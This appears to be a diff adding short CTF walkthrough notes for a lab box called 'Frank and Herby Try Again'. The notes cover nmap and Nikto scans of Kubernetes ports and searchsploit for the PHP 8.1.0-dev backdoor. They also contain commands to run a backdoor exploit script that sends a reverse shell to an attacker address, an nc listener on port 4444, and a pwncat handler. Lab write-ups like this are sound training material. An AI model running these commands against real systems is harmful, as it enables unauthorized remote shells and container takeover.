@@ -1,0 +1,24 @@
+Frank and Herby Try Again:
+
+https://www.youtube.com/watch?v=maRv1a4y5mE&t=30s
+
+1. nmap scan
+   10255/tcp open unknown
+   10259/tcp open unknown
+   25000/tcp 
+2. http://<AttackBoxIPv4Address>:10255/pods
+3.        ......................:30679 
+ - ICMP URL Resolution of Php page
+4. Try Nikto -h scan http://<...>:30679 and whatweb tools
+5. searchsploit for related keywords: "PHP/8.1.0-dev", "8.1.0-dev"
+- PHP weak against dev-backdoor shells...
+
+  i. Terminal 1: python3 php-backdoor.py 'http://<AttackBoxIPv4>:30679/' <AttackerBoxIPv4Addr>
+  ii. Terminal 2: nc -nlvp 4444
+
+Root Credentials of Box Container
+kubectl, and 'pwncat -cs -lp 4444' command...
+
+
+ 
+       
